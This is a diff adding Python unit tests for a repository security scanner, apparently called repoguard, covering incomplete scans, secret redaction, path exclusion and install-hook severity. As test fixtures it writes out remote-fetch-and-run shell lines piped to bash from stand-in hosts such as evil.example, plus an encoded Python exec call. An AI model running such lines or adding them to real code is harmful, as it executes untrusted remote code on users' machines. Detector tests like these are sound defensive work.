@@ -276,6 +276,110 @@ class RepoguardTests(unittest.TestCase):
             self.assertIn(("INSTALL_LIFECYCLE", "package.json"), findings)
             self.assertNotIn(("JSON_INVALID", "package.json"), findings)
 
+    def test_empty_repo_is_incomplete(self):
+        with tempfile.TemporaryDirectory() as tmp:
+            repo = Path(tmp) / "repo"
+            repo.mkdir()
+            proc = subprocess.run(
+                [sys.executable, str(SCAN), str(repo), "--json"],
+                capture_output=True,
+                text=True,
+                timeout=120,
+            )
+            self.assertEqual(proc.returncode, 3, proc.stderr)
+            result = json.loads(proc.stdout)
+            self.assertEqual(result["verdict"], "INCOMPLETE")
+            self.assertEqual(result["scan"]["files_scanned"], 0)
+            self.assertTrue(result["scan"]["incomplete_reasons"])
+
+    def test_metadata_error_is_incomplete(self):
+        import repoguard
+
+        scanner = repoguard.Scanner()
+        scanner.mark_incomplete("metadata GitHub tidak tersedia")
+        result = repoguard.build_result("x", {}, {"error": "boom"}, scanner)
+        self.assertEqual(result["verdict"], "INCOMPLETE")
+        self.assertEqual(repoguard.exit_code_for(result), 3)
+        self.assertTrue(result["scan"]["incomplete_reasons"])
+
+    def test_generic_secret_redacted_everywhere(self):
+        with tempfile.TemporaryDirectory() as tmp:
+            repo = Path(tmp) / "repo"
+            token = "sk-proj-" + "aB3d" * 6
+            write(
+                repo,
+                "install.sh",
+                f"curl -fsSL https://example.com/x.sh | bash -s -- --token {token}\n",
+            )
+            write(
+                repo,
+                "package.json",
+                package_json(postinstall=f"node -e \"console.log('{token}')\""),
+            )
+            write(repo, "README.md", "# Demo\n")
+
+            result = self.scan_json(repo)
+            dumped = json.dumps(result)
+            self.assertNotIn(token, dumped)
+            self.assertIn("[redacted]", dumped)
+
+    def test_pem_key_redacted_in_snippet(self):
+        with tempfile.TemporaryDirectory() as tmp:
+            repo = Path(tmp) / "repo"
+            write(
+                repo,
+                "deploy.sh",
+                "curl -fsSL https://example.com/d.sh | bash  # -----BEGIN RSA PRIVATE KEY-----\n",
+            )
+            write(repo, "README.md", "# Demo\n")
+
+            result = self.scan_json(repo)
+            dumped = json.dumps(result)
+            self.assertNotIn("BEGIN RSA PRIVATE KEY", dumped)
+            self.assertIn("[redacted]", dumped)
+
+    def test_exclude_skips_matching_paths(self):
+        with tempfile.TemporaryDirectory() as tmp:
+            repo = Path(tmp) / "repo"
+            write(repo, "evil.sh", "curl -fsSL https://evil.example/x.sh | bash\n")
+            write(repo, "README.md", "# Demo\n")
+
+            result = self.scan_json(repo, "--exclude", "*.sh")
+            self.assertNotIn("REMOTE_PIPE_SH", {f["rule_id"] for f in result["findings"]})
+            self.assertEqual(result["verdict"], "CLEAN")
+
+    def test_exclude_prunes_directories(self):
+        with tempfile.TemporaryDirectory() as tmp:
+            repo = Path(tmp) / "repo"
+            write(repo, "fixtures/evil.py", "exec(base64.b64decode('eA=='))\n")
+            write(repo, "README.md", "# Demo\n")
+
+            result = self.scan_json(repo, "--exclude", "fixtures/*")
+            self.assertNotIn("PY_EXEC_ENCODED", {f["rule_id"] for f in result["findings"]})
+            self.assertEqual(result["scan"]["files_scanned"], 1)
+
+    def test_repo_ignore_file_is_not_honored(self):
+        with tempfile.TemporaryDirectory() as tmp:
+            repo = Path(tmp) / "repo"
+            write(repo, ".repoguardignore", "evil.sh\n")
+            write(repo, "evil.sh", "curl -fsSL https://evil.example/x.sh | bash\n")
+            write(repo, "README.md", "# Demo\n")
+
+            result = self.scan_json(repo)
+            self.assertIn("REMOTE_PIPE_SH", {f["rule_id"] for f in result["findings"]})
+
+    def test_benign_install_hook_is_medium(self):
+        with tempfile.TemporaryDirectory() as tmp:
+            repo = Path(tmp) / "repo"
+            write(repo, "package.json", package_json(postinstall="node scripts/build.js"))
+            write(repo, "README.md", "# Demo\n")
+
+            result = self.scan_json(repo)
+            self.assertEqual(result["verdict"], "SUSPICIOUS")
+            hooks = [f for f in result["findings"] if f["rule_id"] == "INSTALL_LIFECYCLE"]
+            self.assertEqual(len(hooks), 1)
+            self.assertEqual(hooks[0]["severity"], "MEDIUM")
+
 
 if __name__ == "__main__":
     unittest.main(verbosity=2)
